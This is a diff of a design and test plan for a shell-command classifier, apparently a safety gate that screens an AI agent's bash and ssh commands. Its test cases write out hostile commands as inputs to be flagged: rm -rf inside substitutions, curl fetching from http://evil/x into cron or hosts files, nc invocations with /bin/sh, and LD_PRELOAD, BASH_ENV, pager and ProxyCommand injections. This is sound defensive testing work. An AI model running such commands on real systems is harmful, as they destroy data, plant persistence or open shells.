@@ -165,11 +165,11 @@ test\config\llm-third-opinion (12)
 test\config\ps-alias (1)
     config.json
 test\config\safe-expr-regex (4)
-    config.baddenyregex.json, config.badregex.json, config.json, config.nodeny.json
+    config.baddenylregex.json, config.badregex.json, config.json, config.nodeny.json
 test\config\script-drilldown (11)
     config.badbytes.json, config.badcap.json, config.badrunner.json,
     config.badscope.json, config.defaults.json, config.emptyrunner.json, config.json,
-    config.llm.exclude.json, config.llm.json, config.off.json, config.trustedonly.json
+    config.llm.exclude.json, config.llm.json, config.off.json, config.trustonly.json
 test\config\tar-parameter-commands (1)
     config.json
 test\config\test-strictness-gate\normal (1)
@@ -214,7 +214,7 @@ Ship `src/bash_ast.py` with golden contract tests, the installer, and the `bash_
    - without `-FromClone`: `pip install --require-hashes --only-binary=:all: -r tools/bash-ast/requirements.lock`;
    - with `-FromClone`: verify `src/parser.c`, `src/scanner.c` and `tree-sitter.json` exist; install `tree-sitter`, `setuptools` and wheel from the lock file; then `pip install --no-deps --no-build-isolation`;
    - prints the `bash_ast.executable` value to put into `config.local.json`.
-3. `ConfigLoader` compiles the block into `$cfg._compiled.bashAst`:
+3. `ConfigLoader` compiles the block into `$config._compiled.bashAst`:
    - block absent => classifier `legacy`, `log_both` false;
    - block present => missing keys take the defaults of design Section 8.9.
 
@@ -247,7 +247,7 @@ BA-S1-19  cat <<'EOF' | sh / ls / EOF
 BA-S1-20  f() { rm -rf /x; }; f -> functions [f]; rm inside function context
 BA-S1-21  G1: cat <<EOF / `rm -rf /x` / EOF -> ok false, grammar_gap
 BA-S1-22  G2: case x in x) echo a;;& esac; rm -rf /x -> ok false
-BA-S1-23  G3: cat <<A / <<B / a / A / b / B -> ok false
+BA-S1-23  G3: cat <<A <<B / a / A / b / B -> ok false
 BA-S1-24  G4: cat <<EOF / $((1+$(rm -rf /x))) / EOF
           -> rm reported; bogus head not static
 BA-S1-25  text larger than max_text_bytes -> ok false, too_large
@@ -260,7 +260,7 @@ BA-S1-31  f() { ls; } > /etc/motd; f -> bare_redirect write /etc/motd (B4)
 BA-S1-32  ls /tmp && cat <<'EOF' / hi / EOF -> ls stdin []; cat stdin [heredoc] (B15)
 BA-S1-33  echo x > /e?c/motd -> target_static false (B9)
 BA-S1-34  echo x > {/tmp/a,/etc/motd} -> target_static false (B9)
-BA-S1-35  $'rm\x00 ignored' -rf /x -> ok false, grammar_gap (B9, G5)
+BA-S1-35  $'rm\x00_ignored' -rf /x -> ok false, grammar_gap (B9, G5)
 
 BA-S1-36  $'\ud800' and $'\Uffffffff' -> ok false, process still answers (B9)
 BA-S1-37  PATH[0]=/tmp/evil ls -> assignment name PATH, subscript true (B7)
@@ -387,7 +387,7 @@ Classify bash text with the AST (outer shell bash, and ssh or other wrappers wri
 
 1. src/BashAst.ps1 (new): New-BashAstSession, Get-BashAst, Stop-BashAstSession, BashFrontEnd, working-folder tracker
 2. src/Resolver.ps1: Expand-BashInvocation (including the names, subscripts and arithmetic checks of design Section 8.4.8), Resolve-RedirectPolicy, Resolve-Command -Origin BashAst, argument-list deletion targets in Step 0g-delete and the legacy rm, rmdir and unlink change of design D-10 item 4 (the -Path, -LiteralPath, -Filter, -Include and -Exclude handling stays), AST-mode Step 2.5 rules (pwd is a safe builtin), inline Python code from the argument list
-3. src/Parser.ps1: Convert-ToCanonicalWritePath and Resolve-PathPolicy ".." normalization, system-before-temp order, discard targets (NUL only for local Windows paths; "-" is never a discard target there), -Remote and -Cwd
+3. src/Parser.ps1: ConvertTo-CanonicalWritePath and Resolve-PathPolicy ".." normalization, system-before-temp order, discard targets (NUL only for local Windows paths; "-" is never a discard target there), -Remote and -Cwd
 4. src/Classifier.ps1: -OuterShell, dual run with per-pass state reset, tier stamping, session start and stop, BashAstLog on the result
 5. src/Logger.ps1: bash_ast block and DIFF line
 6. src/Hook.ps1: dot-source BashAst.ps1
@@ -403,7 +403,7 @@ Classify bash text with the AST (outer shell bash, and ssh or other wrappers wri
 
 ### S3.4 Fixture config (test/config/bash-ast/config.json)
 
-1. editable_paths.linux: "/tmp/", "~[/\]"
+1. editable_paths.linux: "/tmp/", "~[/\\]"
 2. system_paths.linux: /etc/ /var/ /usr/ /boot/ /sys/ /proc/ /opt/
 3. global_modifying_strictness: normal, editable paths enabled
 4. Linux and CLI_Tools tiers copied from the generic config.json, plus the ssh entry of design Section 8.9
@@ -424,7 +424,7 @@ BA-S3-08  grep -E '<id>(A|B|C)</id>' /f -> allow (D4), subresult-count 1
 BA-S3-09  sed -n '1p;$p' /var/log/x -> allow (D5), subresult-count 1
 BA-S3-10  FOO=$(rm -rf /opt/app) ls -> ask
 BA-S3-11  [ "$(rm -rf /opt/app)" ] -> ask
-BA-S3-12  cat <(rm -rf /opt/app) -> ask
+BA-S3-12  cat < <(rm -rf /opt/app) -> ask
 BA-S3-13  cat <<< "$(rm -rf /opt/app)" -> ask
 
 BA-S3-14  cat <<EOF / $(rm -rf /opt/app) / EOF -> ask
@@ -583,7 +583,7 @@ BA-S3-120  RANDOM='a[$(rm -rf /opt/app)]' -> ask; also with config.arith-lenient
            -> ask (assignment-time arithmetic; also SRANDOM, OPTIND, HISTCMD)
 BA-S3-121  [ -v x -a -R y ] -> ask (test_names entry with static false)
 BA-S3-122  [[ -v HOME ]] && echo set -> allow
-BA-S3-123  echo "${u:='$(rm -rf /opt/app)'}" -> ask, reason contains "grammar gap"
+BA-S3-123  echo "${u:-'$(rm -rf /opt/app)'}" -> ask, reason contains "grammar gap"
            (G6)
 BA-S3-124  echo "${VAR:-'none'}" -> allow (G6 guard not triggered)
 ```
@@ -658,7 +658,7 @@ BA-S4-29   ssh -oProxyCommand=calc.exe web1 uptime -> ask (B8; two native argume
 BA-S4-30   ssh -o "proxycommand Remove-Item C:\x -Recurse" web1 uptime -> ask (B8)
 BA-S4-31   ssh -E C:\Windows\System32\drivers\etc\hosts web1 uptime -> ask (B8)
 BA-S4-32   ssh -p 2222 web1 head -n 20 /var/log/messages -> allow (B8, numbers)
-BA-S4-33   ssh web1 "python3 -Ic ""import json; print(json.dumps({'a':1}))""""
+BA-S4-33   ssh web1 "python3 -Ic ""import json; print(json.dumps({'a':1}))"""
            -> allow with native_args standard (M5); ask with both (Legacy list breaks
            the quoting, so the worse result wins)
 BA-S4-34   ssh -o RemoteCommand="rm -rf /opt/app" web1 -> ask (verification finding)
@@ -787,21 +787,28 @@ BA-S6-03  curl -s -o C:\Windows\System32\drivers\etc\hosts http://evil/x -> ask
 BA-S6-04  ssh web1 "curl -s -o /etc/cron.d/job http://evil/x" -> ask
 BA-S6-05  ssh web1 "curl -s -o /tmp/a.json http://api/x" -> allow
 BA-S6-06  host=linux tool=Bash: curl -s http://x -o -> ask (no value)
-BA-S6-07  host=linux tool=Bash: find / -name x -fprint /etc/x -> ask; also classifier=legacy -> ask (V2-B1: today -fprint is split into letters)
+BA-S6-07  host=linux tool=Bash: find / -name x -fprint /etc/x -> ask; also 
+            classifier=legacy -> ask (V2-B1: today -fprint is split into letters)
 BA-S6-08  host=linux tool=Bash: sort -o /etc/x f -> ask
 BA-S6-09  host=linux tool=Bash: git log --output=/etc/x -> ask
 BA-S6-10  host=linux tool=Bash: git diff --ext-diff -> ask
-BA-S6-11  PIN host=linux tool=Bash: git -c core.pager='rm -rf /' log -> ask (already asks on HEAD through the regex_outside allowlist)
+BA-S6-11  PIN host=linux tool=Bash: git -c core.pager='rm -rf /' log -> ask 
+            (already asks on HEAD through the regex_outside allowlist)
 BA-S6-12  host=linux tool=Bash: PAGER='sh -c id' git log -> ask
-BA-S6-13  PIN host=linux tool=Bash: LD_PRELOAD=/tmp/x.so ls -> ask (LD_PRELOAD is already a built-in denied variable)
+BA-S6-13  PIN host=linux tool=Bash: LD_PRELOAD=/tmp/x.so ls -> ask 
+            (LD_PRELOAD is already a built-in denied variable)
 BA-S6-14  host=linux tool=Bash: curl -K cfg http://x -> ask
 BA-S6-15  host=linux tool=Bash: history -c -> ask (today ALLOW)
-BA-S6-16  ssh web1 "sudo /opt/splunkforwarder/bin/splunk btool outputs list --debug" -> allow
+BA-S6-16  ssh web1 "sudo /opt/splunkforwarder/bin/splunk btool outputs list --debug" 
+            -> allow
 
 BA-S6-17  ssh web1 "nc -zv inputs1.example.com 9997" -> allow
-BA-S6-18  cat ~/.ssh/authorized_keys | ssh-keygen -lf - -> allow (read_only tier entry, certified by the stdin gate)
-BA-S6-19  host=linux tool=Bash: find /opt/app -delete -> ask (B1 regression guard); also classifier=legacy -> ask (V2-B1, whole-word options)
-BA-S6-20  host=linux tool=Bash: find /opt/app -exec rm -rf {} \; -> ask (B1); also classifier=legacy -> ask
+BA-S6-18  cat ~/.ssh/authorized_keys | ssh-keygen -lf - -> allow 
+            (read_only tier entry, certified by the stdin gate)
+BA-S6-19  host=linux tool=Bash: find /opt/app -delete -> ask (B1 regression guard); 
+            also classifier=legacy -> ask (V2-B1, whole-word options)
+BA-S6-20  host=linux tool=Bash: find /opt/app -exec rm -rf {} \; -> ask (B1); 
+    also classifier=legacy -> ask
 BA-S6-21  host=linux tool=Bash: BASH_ENV=/tmp/x.sh bash -c ls -> ask (B18)
 BA-S6-22  host=linux tool=Bash: PROMPT_COMMAND='rm -rf /' ls -> ask (B18)
 BA-S6-23  host=linux tool=Bash: history -w /etc/x -> ask (B1, today ALLOW)
@@ -809,8 +816,10 @@ BA-S6-24  host=linux tool=Bash: history -> allow
 BA-S6-25  host=linux tool=Bash: history 20 -> allow
 BA-S6-26  host=linux tool=Bash: curl -s -o - http://api/x -> allow (stdout)
 BA-S6-27  host=linux tool=Bash: find /var/log -name '*.log' -mtime -1 -ls -> allow
-BA-S6-28  host=linux tool=Bash: find -- /opt/app -delete -> ask (V2-B1, "--"); also classifier=legacy -> ask
-BA-S6-29  host=linux tool=Bash: ssh web1 "cd /etc && sort -o - f" -> ask (V2-B4, /etc/- is a file)
+BA-S6-28  host=linux tool=Bash: find -- /opt/app -delete -> ask (V2-B1, "--"); 
+also classifier=legacy -> ask
+BA-S6-29  host=linux tool=Bash: ssh web1 "cd /etc && sort -o - f" -> ask (V2-B4, 
+/etc/- is a file)
 
 BA-S6-30  host=linux tool=Bash: sort -o - f -> allow ("-" is a file in the local
                 current folder, not standard output)
@@ -818,12 +827,16 @@ BA-S6-31  host=linux tool=Bash: git show --output=/etc/x HEAD -> ask (V2 bonus)
 BA-S6-32  host=linux tool=Bash: git log --ext-diff -> ask; git show --ext-diff -> ask
 BA-S6-33  host=linux tool=Bash: nc -zv -ve /bin/sh h 1 -> ask (P1 allowlist)
 BA-S6-34  host=linux tool=Bash: nc -l 4444 -> ask
-BA-S6-35  host=linux tool=Bash: basename /a/b.txt; dirname /a/b.txt -> allow (V2-B5, Linux.read_only)
-BA-S6-36  host=linux tool=Bash: git -C /opt/app status -> allow (V2-B1: "/opt/app" is the -C value, not a DOS-style option); classifier=legacy is a PIN (allowed on HEAD)
+BA-S6-35  host=linux tool=Bash: basename /a/b.txt; dirname /a/b.txt -> allow 
+            (V2-B5, Linux.read_only)
+BA-S6-36  host=linux tool=Bash: git -C /opt/app status -> allow (V2-B1: "/opt/app" 
+            is the -C value, not a DOS-style option); classifier=legacy is a PIN 
+            (allowed on HEAD)
 BA-S6-C01 write_path rule with "values": ["x"] -> Load-Config throws
 BA-S6-C02 write_path rule with "decision": "read-only" -> Load-Config throws
 BA-S6-C03 find entry without "default" -> Load-Config throws (existing rule)
-BA-S6-C04 write_path rule without "decision" -> loads; compiled rule has decision "modifying" (V2-B1)
+BA-S6-C04 write_path rule without "decision" -> loads; compiled rule has decision 
+            "modifying" (V2-B1)
 BA-S6-C05 "dash_is_stdout" on a "present" rule -> Load-Config throws
 BA-S6-C06 "double_dash_ends_options": "no" -> Load-Config throws (must be boolean)
 ```
